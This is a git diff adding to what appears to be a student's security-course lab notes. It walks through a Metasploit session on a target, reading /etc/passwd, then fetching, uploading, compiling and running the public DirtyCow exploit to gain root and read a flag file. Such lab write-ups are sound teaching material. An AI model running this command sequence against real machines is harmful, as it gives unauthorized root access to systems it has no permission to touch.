@@ -26,8 +26,46 @@ getuid
 shell
 id
 pwd
+exit
 ```
 ![image](https://user-images.githubusercontent.com/90120192/205133949-9b5eb882-4829-4d14-8f07-95d71618cb32.png)
+
+exit to Metasploit
+```
+python -c 'import pty; pty.spawn("/bin/bash")'
+pwd
+cat /etc/passwd
+uname -a
+```
+
+Initiate DirtyCow
+* in another tab:
+```
+wget https://raw.githubusercontent.com/Firefart/dirtycow/master/dirty.c
+ls
+```
+
+Metasploit terminal:
+```
+upload /home/champuser/sec335/week11/dirty.c /tmp/dirty.c
+shell
+python -c 'import pty; pty.spawn("/bin/bash")'
+cd /tmp
+ls
+gcc dirty.c -o exploit -lcrypt -lpthread
+ls
+chmod +x exploit
+./exploit
+^c, y LEFT OFF HERE
+shell
+python -c 'import pty; pty.spawn("/bin/bash")'
+su firefart
+id
+cd /root
+ls
+cat root-flag.txt
+ls /home
+```
 
 ### Deliverable 1.  A screenshot showing your session information from your foothold session and optionally, a screenshot showing your root shell.
 
